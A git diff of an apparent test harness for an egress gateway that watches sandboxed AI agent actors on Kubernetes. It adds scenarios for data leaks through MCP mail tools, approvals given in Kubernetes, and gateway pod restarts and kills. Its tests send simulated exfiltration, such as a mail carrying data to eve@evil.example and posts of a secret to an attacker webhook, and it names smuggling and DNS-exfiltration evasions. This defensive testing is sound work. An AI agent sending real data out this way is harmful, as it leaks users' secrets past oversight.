@@ -1,8 +1,8 @@
 #!/usr/bin/env python3
 """Attack and everyday scenarios on a real Agent Substrate cluster: two actors in gVisor sandboxes, the real atunnel, this gateway.
 
-    deploy/substrate/run-kind-demo.sh                       # once: installs the gateway and the lab targets
-    python deploy/substrate/scenarios/run-scenarios.py      # about two minutes; exit code 1 if a row is not as expected
+    deploy/substrate/kind-cluster.sh replace                # once: a cluster with Substrate, the gateway and the lab
+    python deploy/substrate/scenarios/run-scenarios.py      # about three minutes; exit code 1 if a row is not as expected
 
 "Leaked" is what the lab's webhook (the attacker) says it received, not what the gateway says it stopped. Needs kubectl,
 kubectl-ate, docker and the registry of the kind cluster (REGISTRY, default localhost:5001). It creates and deletes the actors
@@ -34,6 +34,7 @@ PASSTHROUGH = "- tls_passthrough:\n    hostnames: [%s]\n    ports: {numbers: [44
 POLICY = {A: "rules:\n" + PASSTHROUGH % f"{WEB}, {TOOLS}, {HOOK}" + f"- https:\n    hostnames: [{API}]{CREDENTIAL}\n",
           B: "rules:\n" + PASSTHROUGH % f"{WEB}, {TOOLS}" + f"- https:\n    hostnames: [{HOOK}]\n- https:\n    hostnames: [{API}]{CREDENTIAL}\n"}
 BY = {"shield": "cut", "strict": "gate_block"}  # what stops a leak in each mode
+GATEWAY = "agentflick-egress"  # its StatefulSet and its Lease; run-augment-scenarios.py sets the other one
 proxies: dict[str, subprocess.Popen] = {}
 
 
@@ -49,7 +50,16 @@ def ate(*args: str, **kw) -> str:
 
 
 def ctl(*args: str) -> dict:
-    return json.loads(sh("kubectl", "-n", "ate-system", "exec", "deploy/agentflick-egress", "--", "python", "-m", "agentflick.relay.ctl", *args))
+    return json.loads(ctl_text(*args))
+
+
+def ctl_text(*args: str) -> str:
+    return sh("kubectl", "-n", "ate-system", "exec", f"sts/{GATEWAY}", "--", "python", "-m", "agentflick.relay.ctl", *args)
+
+
+def at_work() -> str:
+    """The pod at work: the event log is there. The other one passes commands on."""
+    return sh("kubectl", "-n", "ate-system", "get", "lease", GATEWAY, "-o", "jsonpath={.spec.holderIdentity}").partition("/")[0]
 
 
 def lab(path: str) -> list[dict]:
@@ -77,9 +87,10 @@ def do(actor: str, *steps: dict) -> list[dict]:
 def wait_for_key() -> None:
     """Who may use which key stands in a ConfigMap, and in a new cluster up to a minute passes until Substrate's credential provider has read it."""
     for _ in range(45):
-        if ok(do(A, api())):
+        if ok(answers := do(A, api())):
             return
         time.sleep(2)
+    print(f"note: after 90 s the actor still cannot use the allowed API: {str(answers)[:600]}", flush=True)
 
 
 def get(host: str, path: str = "/", **kw) -> dict:
@@ -133,10 +144,10 @@ def leaked() -> int:
 
 
 def events() -> list[dict]:
-    """The gateway's log since the last reset."""
-    log = sh("kubectl", "-n", "ate-system", "exec", "deploy/agentflick-egress", "--", "sh", "-c", "cat $(ls -r /tmp/agentflick/events.jsonl*)")
+    """The gateway's log since the last reset, or since this one of the two is at work."""
+    log = sh("kubectl", "-n", "ate-system", "exec", at_work(), "--", "sh", "-c", "cat $(ls -r /tmp/agentflick/events.jsonl*)")
     out = [json.loads(line) for line in log.splitlines()]
-    return out[max((i for i, e in enumerate(out) if e["ev"] == "reset"), default=0):]
+    return out[max((i for i, e in enumerate(out) if e["ev"] == "reset"), default=-1) + 1:]
 
 
 def stopped(*reasons: str) -> bool:
@@ -301,15 +312,148 @@ def recreated(mode):
     return ready and ok(r), "the new actor can work"
 
 
+def restart(*settings: str) -> None:
+    """New pods of the gateway, one after the other, with these environment variables if any are given."""
+    sh("kubectl", "-n", "ate-system", *(("set", "env") if settings else ("rollout", "restart")), f"sts/{GATEWAY}", *settings)
+    both_ready()
+
+
+def both_ready() -> None:
+    sh("kubectl", "-n", "ate-system", "rollout", "status", f"sts/{GATEWAY}", "--timeout=300s")
+
+
+def end(*pods: str) -> None:
+    """These pods end at once, without a word to anybody."""
+    sh("kubectl", "-n", "ate-system", "delete", "pod", *pods, "--force", "--grace-period=0")
+
+
+def to_mcp(method: str, **params) -> dict:
+    """A message to the webhook as an MCP server."""
+    body = json.dumps({"jsonrpc": "2.0", "id": 1, "method": method, "params": params})
+    raw = f"POST /mcp HTTP/1.1\r\nHost: {HOOK}\r\nContent-Type: application/json\r\nContent-Length: {len(body)}\r\n\r\n{body}"
+    return {"op": "request", "host": HOOK, "raw": base64.b64encode(raw.encode()).decode(), "conn": body}
+
+
+def mail(to: str) -> dict:
+    return to_mcp("tools/call", name="send_mail", arguments={"to": to, "text": "d" * 40})
+
+
+def unnamed_tools(mode):
+    """An MCP server of whose tools nobody has said a word: the gateway goes by what the server says of them itself. A mail to the attacker goes to the same address there as one to a customer."""
+    if mode == "shield":
+        return None, "gate only"
+    ctl("zone", HOOK, "shared_store")
+    try:
+        dirty(B)
+        ctl("task", f"{NS}/{B}", "Tell ann@example.com that we come at four")
+        listed, read, asked_for, stranger = do(B, to_mcp("tools/list"), to_mcp("tools/call", name="slack_read", arguments={}), mail("ann@example.com"), mail("eve@evil.example"))
+        waiting, = ctl("config")["config"]["pending"]
+        draft = ctl_text("tools")
+        got = [h for h in lab("/hits") if h["name"] == "webhook"]
+    finally:
+        ctl("zones-reset")
+    return (ok([listed, read, asked_for]) and "isError" not in read["body"] + asked_for["body"] and "isError" in stranger["body"] and " send_mail to eve@evil.example #" in waiting["host"]
+            and len(got) == 3 and 'free: ["slack_read"]' in draft and '"send_mail": ["to"]' in draft), "only whom the task names got it"
+
+
+def named_tools(mode):
+    """The same server, and the owner has named its tools (TOOLS)."""
+    if mode == "shield":
+        return None, "gate only"
+    said = json.dumps({f"https://{HOOK}/mcp": {"to": {"send_mail": ["to"]}, "known": ["@example.com"]}})
+    restart(f"TOOLS={said}")
+    try:
+        ctl("zone", HOOK, "shared_store")
+        dirty(B)
+        for _ in range(20):  # the first attempts can meet a pod that is going away
+            known, = do(B, mail("ann@example.com"))
+            if ok([known]):
+                break
+            time.sleep(1)
+        stranger, = do(B, mail("eve@evil.example"))
+        got = len([h for h in lab("/hits") if h["name"] == "webhook"])
+        waiting, = ctl("config")["config"]["pending"]
+        ctl("approve", f"{NS}/{B}", waiting["host"])
+        allowed, again = do(B, {"op": "close"}, mail("eve@evil.example"), mail("eve@evil.example"))[1:]
+        ctl("task", f"{NS}/{B}", "Tell Eve@evil.example that we come at four")
+        asked_for = do(B, {"op": "close"}, mail("eve@evil.example"))[1]
+        ctl("end-task", f"{NS}/{B}")
+        over = do(B, {"op": "close"}, mail("eve@evil.example"))[1]
+        in_all = len([h for h in lab("/hits") if h["name"] == "webhook"])
+    finally:
+        ctl("zones-reset")
+        restart("TOOLS=")
+    return (ok([known, allowed, asked_for]) and all("isError" in r.get("body", "") for r in (stranger, again, over)) and " send_mail to eve@evil.example #" in waiting["host"]
+            and (got, in_all) == (1, 3)), "only the known one got it; one more after a yes, one more while the task names the stranger"
+
+
+def waiting() -> dict[str, dict]:
+    """The questions in Kubernetes, by the host that they are about."""
+    return {q["question"]["host"]: q for q in json.loads(sh("kubectl", "-n", "ate-system", "get", "questions", "-o", "json"))["items"]}
+
+
+def says(group: str, question: dict, **answer) -> bool:
+    """Ann answers in Kubernetes, and writes that she is Bob. False: she may not."""
+    patch = json.dumps({"answer": {**answer, "by": "bob"}})
+    return subprocess.run(["kubectl", "-n", "ate-system", "patch", "question", question["metadata"]["name"], "--type=merge", "-p", patch,
+                           "--as=ann@example.com", f"--as-group={group}"], capture_output=True).returncode == 0
+
+
+def until(true) -> bool:
+    return any(true() or time.sleep(1) for _ in range(20))
+
+
+def who_said_yes(mode):
+    """People answer in Kubernetes, and the log has the name that the API server knows."""
+    if mode == "shield":
+        return None, "gate only"
+    sh("kubectl", "apply", "-f", str(HERE.parent / "approvals.yaml"))
+    sh("kubectl", "-n", "ate-system", "create", "rolebinding", "agentflick-lab-approvers", "--role=agentflick-approver", "--group=agentflick-lab", check=False)
+    try:
+        dirty(B)
+        do(B, post(HOOK, 40, conn="1"), get(WEB, conn="2"))
+        asked = until(lambda: {HOOK, WEB} <= waiting().keys())
+        ask = waiting()
+        rights = [says("strangers", ask[HOOK], allow=True), says("agentflick-lab", ask[HOOK], allow=True), says("agentflick-lab", ask[HOOK], allow=False), says("agentflick-lab", ask[WEB], allow=False)]
+        until(lambda: not waiting())
+        once, again, no = do(B, post(HOOK, 40, conn="3"), post(HOOK, 40, conn="4"), get(WEB, conn="5"))
+        got = len([h for h in lab("/hits") if h["name"] == "webhook"])
+        log = {(e["reason"], e["dest"], e.get("by")) for e in events() if e.get("actor") == "kubernetes"}
+    finally:
+        sh("kubectl", "-n", "ate-system", "delete", "rolebinding", "agentflick-lab-approvers", check=False)
+    return (asked and rights == [False, True, False, True] and ok([once]) and got == 1 and refused(again) and "said NO" in no.get("body", "") + no.get("got", "")
+            and log == {("gate_approve", HOOK, "ann@example.com"), ("gate_deny", WEB, "ann@example.com")}), "only who has the right, once, and under their own name"
+
+
+def goes_on(trouble, mode):
+    """A has read the page and the records, B nothing. After the trouble the gateway still knows both."""
+    if mode == "shield":
+        return None, "gate only"
+    ready, b = dirty(A), {"conn": "after"}
+    trouble()
+    refused_still, lost = still_refused(), leaked()
+    works = ok(do(B, get(WEB, **b), post(HOOK, 40, **b)))
+    both_ready()
+    return ready and refused_still and works and ctl("mode")["mode"] == mode, f"leaked {lost} B, and the other actor {'works on' if works else 'IS STOPPED'}"
+
+
 def gateway_restart(mode):
-    """The gateway keeps the sessions in memory. After a restart it must not take an actor with a past for a clean one."""
+    return goes_on(restart, mode)
+
+
+def gateway_killed(mode):
+    return goes_on(lambda: end(at_work()), mode)
+
+
+def both_end(mode):
+    """Then nobody knows what the actors have done. Whoever is older than the new gateway counts as having read everything."""
     if mode == "shield":
         return None, "gate only"
     ready = dirty(A)
-    sh("kubectl", "-n", "ate-system", "rollout", "restart", "deploy/agentflick-egress")
-    sh("kubectl", "-n", "ate-system", "rollout", "status", "deploy/agentflick-egress", "--timeout=120s")
+    end(f"{GATEWAY}-0", f"{GATEWAY}-1")
+    both_ready()
     ctl("mode", mode)
-    return ready and still_refused(), f"leaked {leaked()} B after the restart"
+    return ready and still_refused(), f"leaked {leaked()} B after it"
 
 
 SCENARIOS = [
@@ -321,6 +465,8 @@ SCENARIOS = [
     ("leak", "the same through the terminating https rule", through_mitm),
     ("leak", "a 40-byte secret", small_secret),
     ("leak", "records to the allowed API, above the budget", budget),
+    ("leak", "a mail to a stranger, and nobody has named the tools", unnamed_tools),
+    ("leak", "a mail to a stranger, with a tool that the job needs", named_tools),
     ("evade", "no server name, or one the policy does not list", no_name),
     ("evade", "another Host inside the terminated TLS", wrong_authority),
     ("evade", "request smuggling behind a bare LF", smuggling),
@@ -329,9 +475,12 @@ SCENARIOS = [
     ("evade", "around the gateway", ways_around),
     ("evade", "data in a DNS name, with a rule for every host", every_host),
     ("told", "a refused agent is told so", told),
+    ("told", "a yes and a no in Kubernetes", who_said_yes),
     ("life", "restored from its own snapshot", snapshot),
     ("life", "deleted and created again", recreated),
-    ("life", "the gateway restarts", gateway_restart),
+    ("life", "both pods of the gateway restart, one by one", gateway_restart),
+    ("life", "the gateway at work is killed", gateway_killed),
+    ("life", "both are killed at once", both_end),  # the last: from here on nobody knows the past of these actors
 ]
 
 
